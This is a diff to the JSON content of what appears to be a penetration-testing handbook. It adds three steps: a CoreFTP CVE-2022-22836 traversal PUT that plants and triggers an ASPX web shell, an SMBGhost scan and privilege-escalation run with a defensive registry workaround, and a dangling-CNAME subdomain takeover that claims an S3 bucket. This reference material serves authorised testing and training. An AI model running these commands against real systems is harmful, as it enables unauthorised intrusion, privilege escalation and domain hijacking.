@@ -6121,9 +6121,58 @@
      "tables": []
     },
     {
+     "id": "ftp-known-vulnerability-spot-check-coreftp-cve-2022-22836",
+     "title": "Known-vulnerability spot check: CoreFTP (CVE-2022-22836)",
+     "rawTitle": "10. Known-vulnerability spot check: CoreFTP (CVE-2022-22836)",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "ftp-13",
+       "n": "13",
+       "title": "CoreFTP HTTPS PUT traversal",
+       "priority": "Conditional",
+       "priorityRaw": "Conditional",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "curl -k -I https://<TARGET_IP>/\ncurl -k -s -u <USERNAME>:<PASSWORD> https://<TARGET_IP>/ | head"
+        },
+        {
+         "lang": "bash",
+         "code": "# proof of write: escape the sandbox before the path is normalised\ncurl -k -X PUT -H \"Host: <TARGET_IP>\" --basic -u <USERNAME>:<PASSWORD> \\\n  --data-binary \"poc\" --path-as-is \"https://<TARGET_IP>/../../../../../../whoops\""
+        },
+        {
+         "lang": "bash",
+         "code": "# place an ASPX shell in the IIS root, then trigger it\ncurl -k -X PUT -H \"Host: <TARGET_IP>\" --basic -u <USERNAME>:<PASSWORD> \\\n  --data-binary \"@<FILE>\" --path-as-is \"https://<TARGET_IP>/../../../../../../inetpub/wwwroot/shell.aspx\"\ncurl -s \"http://<TARGET_IP>/shell.aspx?cmd=whoami\""
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "prereqs": "Core FTP Server below build 727 with its HTTPS interface enabled and a working account — the flaw is in the HTTPS side, not the FTP protocol, and it is a path-traversal arbitrary file write.",
+        "lookFor": "a `Server: Core FTP` banner below build 727, the traversal proof file landing outside the sandbox, and command output from the uploaded shell.",
+        "decision": "build below 727 and the PUT succeeds → confirm the file on the target, then drop a shell ([payloads page](#/p/shell-payloads)). Build 727 or later, or the PUT is rejected → not vulnerable; stop and stay with the version checks in Steps 10-12.",
+        "next": "Payloads & Web Shells for the shell, then file-transfer and cleanup.",
+        "mistake": "letting the client normalise `../`. Plain `curl` without `--path-as-is` (and every browser) collapses the traversal before it leaves the box.",
+        "evidence": "the version/build banner, the exact PUT request, the created file path, and the `whoami` output."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "ftp",
+       "tags": [
+        "ftp"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
      "id": "ftp-troubleshooting",
      "title": "Troubleshooting",
-     "rawTitle": "10. Troubleshooting",
+     "rawTitle": "11. Troubleshooting",
      "blocks": [
       {
        "type": "table",
@@ -6180,7 +6229,7 @@
     {
      "id": "ftp-quick-workflow",
      "title": "Quick workflow",
-     "rawTitle": "11. Quick workflow",
+     "rawTitle": "12. Quick workflow",
      "blocks": [
       {
        "type": "ol",
@@ -6210,7 +6259,7 @@
     {
      "id": "ftp-evidence-to-preserve",
      "title": "Evidence to preserve",
-     "rawTitle": "12. Evidence to preserve",
+     "rawTitle": "13. Evidence to preserve",
      "blocks": [
       {
        "type": "ul",
@@ -6227,7 +6276,7 @@
     {
      "id": "ftp-references",
      "title": "References",
-     "rawTitle": "14. References",
+     "rawTitle": "15. References",
      "blocks": [
       {
        "type": "ul",
@@ -6243,18 +6292,22 @@
     {
      "id": "ftp-verification-note",
      "title": "Verification note",
-     "rawTitle": "15. Verification note",
+     "rawTitle": "16. Verification note",
      "blocks": [
       {
        "type": "p",
        "text": "Flags were checked against the local `ftp`, `wget` and `nmap` help output. No FTP session was opened against a live host for this page; everything is **Syntax Checked** or **Documented**. The `ftp -p` clarification (passive mode, not port) is a correction of a common misreading, not a lab result."
+      },
+      {
+       "type": "p",
+       "text": "Step 13 was adapted from the private lotus-vault field notes and checked against the local `curl` help output. CVE-2022-22836 is environment specific: it needs Core FTP Server below build 727 with the HTTPS service enabled, and no such server was available here, so the step is **Documented**. The `--path-as-is` flag is the whole point — without it the client normalises the traversal."
       }
      ],
      "tables": []
     }
    ],
-   "stepCount": 12,
-   "commandCount": 12
+   "stepCount": 13,
+   "commandCount": 15
   },
   {
    "id": "4011e51238b58123b446cc627bc02913",
@@ -7914,6 +7967,55 @@
      "tables": []
     },
     {
+     "id": "smb-known-vulnerability-spot-checks",
+     "title": "Known-vulnerability spot checks",
+     "rawTitle": "Known-vulnerability spot checks",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "smb-24",
+       "n": "24",
+       "title": "SMBGhost (CVE-2020-0796)",
+       "priority": "Conditional",
+       "priorityRaw": "Conditional",
+       "runOn": "either",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "nmap -p445 --script smb-vuln-cve-2020-0796 <TARGET_IP>\nnxc smb <TARGET_IP> -u '' -p '' --shares"
+        },
+        {
+         "lang": "bash",
+         "code": "# on the target as a low-privilege user: local privilege escalation\n.\\cve-2020-0796-lpe.exe\nwhoami"
+        },
+        {
+         "lang": "powershell",
+         "code": "# defensive workaround only, if you administer the host\nSet-ItemProperty -Path \"HKLM:\\SYSTEM\\CurrentControlSet\\Services\\LanmanServer\\Parameters\" `\n  -Name DisableCompression -Type DWORD -Value 1 -Force"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "prereqs": "Windows 10 1903/1909 or Server 2019 below the March 2020 patch, with SMBv3 compression enabled. The check is read-only; the exploit is kernel memory corruption and is not.",
+        "lookFor": "`VULNERABLE` from the NSE check (or a positive compression response from a Python scanner), an OS build in the affected range, and `NT AUTHORITY\\SYSTEM` after the LPE binary.",
+        "decision": "the script says vulnerable *and* the build matches → test the LPE only in a snapshot. Script missing, erroring or negative → confirm the build by hand and move on rather than guessing.",
+        "next": "[Windows Privilege Escalation](#/p/windows-privesc) to consolidate, or Step 21 to compare with MS17-010.",
+        "mistake": "firing a kernel exploit at a fragile exam VM. SMBGhost corrupts kernel memory, and the wrong build blue-screens the host.",
+        "evidence": "the scanner output, the OS build and version, and the post-exploit `whoami`."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "smb",
+       "tags": [
+        "smb"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
      "id": "smb-references",
      "title": "References",
      "rawTitle": "M. References",
@@ -7924,7 +8026,8 @@
         "Samba `smbclient` manual: [https://www.samba.org/samba/docs/current/man-html/smbclient.1.html](https://www.samba.org/samba/docs/current/man-html/smbclient.1.html)",
         "smbmap usage: [https://github.com/ShawnDEvans/smbmap](https://github.com/ShawnDEvans/smbmap)",
         "NetExec wiki: [https://www.netexec.wiki/](https://www.netexec.wiki/)",
-        "MS17-010 advisory: [https://learn.microsoft.com/en-us/security-updates/securitybulletins/2017/ms17-010](https://learn.microsoft.com/en-us/security-updates/securitybulletins/2017/ms17-010)"
+        "MS17-010 advisory: [https://learn.microsoft.com/en-us/security-updates/securitybulletins/2017/ms17-010](https://learn.microsoft.com/en-us/security-updates/securitybulletins/2017/ms17-010)",
+        "CVE-2020-0796 (SMBGhost) advisory: [https://msrc.microsoft.com/update-guide/vulnerability/CVE-2020-0796](https://msrc.microsoft.com/update-guide/vulnerability/CVE-2020-0796)"
        ]
       }
      ],
@@ -7938,13 +8041,17 @@
       {
        "type": "p",
        "text": "Flags were checked against `smbclient --help`, `smbmap -h` and `nxc smb --help` on this machine. The `smbmap -R` defect was reproduced (`unrecognized arguments: -R x`), which is why this page uses lowercase `-r` throughout. No SMB session was opened against a live host for this page, so nothing here is **Lab Tested**."
+      },
+      {
+       "type": "p",
+       "text": "Step 24 was adapted from the private lotus-vault field notes. The `smb-vuln-cve-2020-0796` NSE script is a community addition and is not in the stock Nmap script set on this machine, so the step names it as an optional check and pairs it with the build/compression confirmation. SMBGhost is kernel-level and version specific; no host was scanned or exploited here, so the step is **Documented**."
       }
      ],
      "tables": []
     }
    ],
-   "stepCount": 23,
-   "commandCount": 20
+   "stepCount": 24,
+   "commandCount": 23
   },
   {
    "id": "4011e51238b581b49f33e6d71a304549",
@@ -8349,9 +8456,58 @@
      "tables": []
     },
     {
+     "id": "dns-subdomain-takeover-dangling-cname",
+     "title": "Subdomain takeover (dangling CNAME)",
+     "rawTitle": "8. Subdomain takeover (dangling CNAME)",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "dns-10",
+       "n": "10",
+       "title": "Find and claim a dangling CNAME",
+       "priority": "Conditional",
+       "priorityRaw": "Conditional",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "dig CNAME <SUBDOMAIN>.<DOMAIN> +short\nwhile read -r s; do dig CNAME \"$s\" +short; done < <OUTPUT_FILE> | sort -u"
+        },
+        {
+         "lang": "bash",
+         "code": "# scanners are not installed by default; install from source or go\nsubzy run --targets <OUTPUT_FILE> --concurrency 20\nsubjack -w <OUTPUT_FILE> -t 50 -timeout 30 -ssl -v"
+        },
+        {
+         "lang": "bash",
+         "code": "# confirm the orphan: the provider's \"no such resource\" page is the signal\ncurl -s -I \"http://<SUBDOMAIN>.<DOMAIN>\" | head\naws s3api create-bucket --bucket <SUBDOMAIN>.<DOMAIN> --region us-east-1"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "prereqs": "a name in scope whose CNAME points at a cloud service the owner no longer controls (S3, GitHub Pages, Heroku, Azure). Claiming a resource is only authorised when the engagement permits it — otherwise stop at the proof.",
+        "lookFor": "a CNAME into a cloud provider plus that provider's missing-resource response: S3 `NoSuchBucket`, GitHub's *There isn't a GitHub Pages site here*, or Heroku's *No such app*.",
+        "decision": "the target is dangling and the name is claimable → claim it, serve a harmless marker, and record the proof. The name resolves to a live, owned resource → not a takeover; move on.",
+        "next": "report the record and the claim; remove the marker and the claimed resource when the engagement ends.",
+        "mistake": "serving content on a claimed bucket. A takeover proof is a marker file, not a phishing page or a credential form.",
+        "evidence": "the CNAME, the provider error response, the claim command, and the URL of the marker page."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "dns",
+       "tags": [
+        "dns"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
      "id": "dns-troubleshooting",
      "title": "Troubleshooting",
-     "rawTitle": "8. Troubleshooting",
+     "rawTitle": "9. Troubleshooting",
      "blocks": [
       {
        "type": "table",
@@ -8403,7 +8559,7 @@
     {
      "id": "dns-quick-workflow",
      "title": "Quick workflow",
-     "rawTitle": "9. Quick workflow",
+     "rawTitle": "10. Quick workflow",
      "blocks": [
       {
        "type": "ol",
@@ -8413,6 +8569,7 @@
         "`dig axfr @<TARGET_IP> <DOMAIN>` — transfers, then against each NS.",
         "`dnsenum --dnsserver <TARGET_IP> -f <WORDLIST> <DOMAIN>` — brute force.",
         "Add names to `/etc/hosts` and probe them.",
+        "`dig CNAME` every discovered name — a dangling cloud CNAME is a takeover candidate (Step 10).",
         "In AD: query the SRV records, then move to the AD page."
        ]
       }
@@ -8422,7 +8579,7 @@
     {
      "id": "dns-evidence-to-preserve",
      "title": "Evidence to preserve",
-     "rawTitle": "10. Evidence to preserve",
+     "rawTitle": "11. Evidence to preserve",
      "blocks": [
       {
        "type": "ul",
@@ -8439,14 +8596,16 @@
     {
      "id": "dns-references",
      "title": "References",
-     "rawTitle": "12. References",
+     "rawTitle": "13. References",
      "blocks": [
       {
        "type": "ul",
        "items": [
         "`dig` manual: [https://bind9.readthedocs.io/en/latest/manpages.html](https://bind9.readthedocs.io/en/latest/manpages.html)",
         "DNS record types: [https://www.rfc-editor.org/rfc/rfc1035](https://www.rfc-editor.org/rfc/rfc1035)",
-        "dnsrecon: [https://github.com/darkoperator/dnsrecon](https://github.com/darkoperator/dnsrecon)"
+        "dnsrecon: [https://github.com/darkoperator/dnsrecon](https://github.com/darkoperator/dnsrecon)",
+        "Subdomain takeover (can-i-take-over-xyz): [https://github.com/EdOverflow/can-i-take-over-xyz](https://github.com/EdOverflow/can-i-take-over-xyz)",
+        "subzy: [https://github.com/LukaSikic/subzy](https://github.com/LukaSikic/subzy)"
        ]
       }
      ],
@@ -8455,18 +8614,22 @@
     {
      "id": "dns-verification-note",
      "title": "Verification note",
-     "rawTitle": "13. Verification note",
+     "rawTitle": "14. Verification note",
      "blocks": [
       {
        "type": "p",
        "text": "Flags were checked against the local `dig`, `dnsenum` and `dnsrecon` help output. No query was sent to a live target for this page, so all statuses are **Syntax Checked** or **Documented**."
+      },
+      {
+       "type": "p",
+       "text": "Step 10 was adapted from the private lotus-vault field notes. `subzy`, `subjack` and the AWS CLI are not installed on this machine, so the step names them as optional scanners, shows the plain `dig`/`curl` path that needs no extra tooling, and marks the claim command as requiring the AWS CLI and authorisation. No takeover was performed, so the step is **Documented**."
       }
      ],
      "tables": []
     }
    ],
-   "stepCount": 9,
-   "commandCount": 9
+   "stepCount": 10,
+   "commandCount": 12
   },
   {
    "slug": "nfs",
@@ -37613,7 +37776,7 @@
         [
          "Documented",
          "Standard technique from the source handbook; not executed and not checked against an installed tool.",
-         "417"
+         "420"
         ]
        ]
       },
@@ -38160,7 +38323,7 @@
          "Kali / Linux",
          "user",
          "No default timeout: add --max-time on anything that can hang. -I is HEAD and behaves differently from a GET.",
-         "Troubleshooting, Directory & Virtual Host Enumeration, OSINT & External Footprinting, Vulnerability Assessment, FTP, WinRM, Debug Ports, POP3 & IMAP, Oracle TNS, HTTP & HTTPS, SQL Injection, Cross-Site Scripting, File Inclusion, Command Injection, File Upload, IDOR, XXE, Common Web Applications, Security Filters & HTTP Verb Tampering, Login Brute Forcing, Web Proxies, Shells & File Transfer, File Transfer, Tunneling & Pivoting, Credential Hunting"
+         "Troubleshooting, Directory & Virtual Host Enumeration, OSINT & External Footprinting, Vulnerability Assessment, FTP, DNS, WinRM, Debug Ports, POP3 & IMAP, Oracle TNS, HTTP & HTTPS, SQL Injection, Cross-Site Scripting, File Inclusion, Command Injection, File Upload, IDOR, XXE, Common Web Applications, Security Filters & HTTP Verb Tampering, Login Brute Forcing, Web Proxies, Shells & File Transfer, File Transfer, Tunneling & Pivoting, Credential Hunting"
         ],
         [
          "**feroxbuster**",
@@ -39349,8 +39512,8 @@
    "order": 30,
    "description": "One page per service: detect it, try anonymous access, enumerate it, exploit the misconfiguration and record the result.",
    "pageCount": 18,
-   "stepCount": 157,
-   "commandCount": 174
+   "stepCount": 160,
+   "commandCount": 183
   },
   {
    "id": "web",
